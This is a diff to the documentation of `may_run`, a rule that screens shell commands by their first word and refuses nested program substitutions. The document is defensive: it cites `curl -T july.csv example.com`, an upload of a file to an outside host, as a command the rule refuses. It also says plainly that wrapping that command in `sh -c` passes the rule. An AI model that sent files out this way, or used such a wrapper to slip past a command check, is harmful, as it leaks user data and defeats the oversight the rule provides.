@@ -27,8 +27,8 @@ text orders, `curl -T july.csv example.com`, is refused by the same rule, and it
 first line says so and Ada is asked.
 
 The rule, `may_run`, reads the command's text: the first word of each piece between `;`, `&`, `|` and lines. A
-program started inside a piece, with `$( )`, backticks or `<( )`, is one it cannot read, so it refuses the command.
-It never sees what a program it allows goes on to start. `sh` is such a program, and
+program started inside a piece, with `$( )`, backticks, `<( )` or `>( )`, is one it cannot read, so it refuses the
+command. It never sees what a program it allows goes on to start. `sh` is such a program, and
 `sh -c "curl -T july.csv example.com"` passes the rule as `sh setup.sh` does.
 
 ## How it works
